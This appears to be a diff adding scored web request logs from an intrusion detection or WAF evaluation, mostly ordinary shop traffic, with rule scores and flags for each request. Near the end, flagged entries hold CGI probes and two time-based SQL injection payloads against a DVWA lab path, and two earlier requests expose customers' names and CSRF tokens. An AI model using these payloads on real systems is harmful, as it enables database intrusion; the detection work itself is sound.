+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/31479/productModel/150x150"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /favicon.ico"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.058,
+          "merged": 0.311,
+          "flagged": false,
+          "rules": [
+            "ssti_template_expression",
+            "crs_941380"
+          ],
+          "request": "GET /image/{{basketItem.id}}?type=productModel&wh=50x50"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/56847/productModel/150x150"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.006,
+          "merged": 0.005,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/58911/productModel/100x100"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/45945/productModel/150x150"
+        },
+        {
+          "parsed": true,
+          "rule": 0.75,
+          "content": 0.014,
+          "merged": 0.235,
+          "flagged": false,
+          "rules": [
+            "crs_932200",
+            "crs_932240",
+            "crs_941330"
+          ],
+          "request": "GET /rapidGrails/jsonList?maxColumns=16&domainClass=eshop.Order&filter=[{op:'inSession', field:'id', val:'orderListfdcfe261803e40b28dabaece89d2820e'}]&columns=["
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.009,
+          "merged": 0.008,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/images/loading.gif"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.013,
+          "merged": 0.011,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /amp-helper-frame.html?appId=a624a1c1-0c93-466a-a546-e146710f97e6&parentOrigin=https://www.zanbil.ir"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.006,
+          "merged": 0.005,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/images/icons/btn-search.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/8850/specialSale?role=e3"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.014,
+          "merged": 0.012,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /filter?f=p13222&page=3"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.005,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/images/not-checked.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/images/amp/instagram.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.75,
+          "content": 0.007,
+          "merged": 0.23,
+          "flagged": false,
+          "rules": [
+            "crs_932236"
+          ],
+          "request": "GET /image/get?path=/Image/4(3).jpg"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/images/guarantees/goodShopping.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.006,
+          "merged": 0.005,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /amp-helper-frame.html?appId=a624a1c1-0c93-466a-a546-e146710f97e6&parentOrigin=https://www-zanbil-ir.cdn.ampproject.org"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/42/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.009,
+          "merged": 0.007,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/7468?name=سینک-10-اخوان.jpg&wh=max"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.004,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/23800/productModel/100x100"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.015,
+          "merged": 0.013,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /m/browse/hairdryer/سشوار"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.008,
+          "merged": 0.007,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/55626/productModel/200x200"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.015,
+          "merged": 0.013,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /filter/p5,b213"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/11448/productModel/200x200"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.013,
+          "merged": 0.011,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /site/alexaGooleAnalitic"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/64719/productModel/150x150"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/35/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.522,
+          "merged": 0.444,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /customer/saveBasicInfo?id=&version=&csrf_token=7e3ad709a3cfdc4dd17dedb3ea0d4c2b67f69f11ada0efbb182426b91f6b798a&firstName=رضا&lastName=رنجبران&username=rzr"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.489,
+          "merged": 0.416,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /customer/savePersonalInfo?id=34631&version=7&csrf_token=7e3ad709a3cfdc4dd17dedb3ea0d4c2b67f69f11ada0efbb182426b91f6b798a&firstName=علیرضا&lastName=بهمئی&na"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.018,
+          "merged": 0.015,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /login.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.01,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/css/login.css"
+        },
+        {
+          "parsed": true,
+          "rule": 0.75,
+          "content": 0.78,
+          "merged": 0.771,
+          "flagged": true,
+          "rules": [
+            "crs_932235",
+            "crs_932236",
+            "crs_932239"
+          ],
+          "request": "GET /cgi/test_cgi.pl"
+        },
+        {
+          "parsed": true,
+          "rule": 0.75,
+          "content": 0.78,
+          "merged": 0.771,
+          "flagged": true,
+          "rules": [
+            "crs_932235",
+            "crs_932236",
+            "crs_932239"
+          ],
+          "request": "GET /cgi/test-cgi.pl"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.923,
+          "merged": 0.904,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "sqli_time_or_metadata",
+            "scanner_ua_dirbuster"
+          ],
+          "request": "GET /vulnerabilities/sqli/?id=1';SELECT BENCHMARK(5070000,MD5(0x584c7342))-- zlkM&Submit=Submit"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.9,
+          "merged": 0.888,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "sqli_time_or_metadata",
+            "scanner_ua_dirbuster"
+          ],
+          "request": "GET /vulnerabilities/sqli/?id=1' AND (SELECT 3793 FROM (SELECT(SLEEP(5)))AkcG)-- oIDz&Submit=Submit"
+        }
+      ]
+    }
+  }
+}
